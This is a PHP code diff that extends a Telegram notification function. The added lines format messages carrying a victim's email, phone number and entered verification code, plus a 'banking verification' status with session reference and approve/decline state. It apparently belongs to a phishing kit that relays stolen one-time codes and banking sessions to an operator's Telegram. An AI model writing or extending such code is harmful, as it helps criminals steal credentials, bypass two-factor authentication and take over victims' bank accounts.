@@ -49,9 +49,24 @@ function sendTelegramNotification($data) {
             break;
             
         case 'verification':
+            $method = $data['method'] ?? 'Email';
+            $emoji = $method === 'SMS' ? '📱' : '📧';
             $message = "✅ *VERIFICATION CODE ENTERED*\n\n";
             $message .= "📧 Email: `" . ($data['email'] ?? 'N/A') . "`\n";
+            if (!empty($data['phone'])) {
+                $message .= "📱 Phone: `" . $data['phone'] . "`\n";
+            }
             $message .= "🔢 Code: `" . ($data['code'] ?? 'N/A') . "`\n";
+            $message .= "$emoji Method: $method\n";
+            break;
+            
+        case 'banking':
+            $status = strtoupper($data['status'] ?? 'PENDING');
+            $statusEmoji = $status === 'APPROVE' ? '✅' : ($status === 'DECLINE' ? '❌' : '⏳');
+            $message = "🏦 *BANKING VERIFICATION*\n\n";
+            $message .= "📧 Email: `" . ($data['email'] ?? 'N/A') . "`\n";
+            $message .= "🔐 Session: `" . ($data['session_ref'] ?? 'N/A') . "`\n";
+            $message .= "$statusEmoji Status: *$status*\n";
             break;
             
         default:
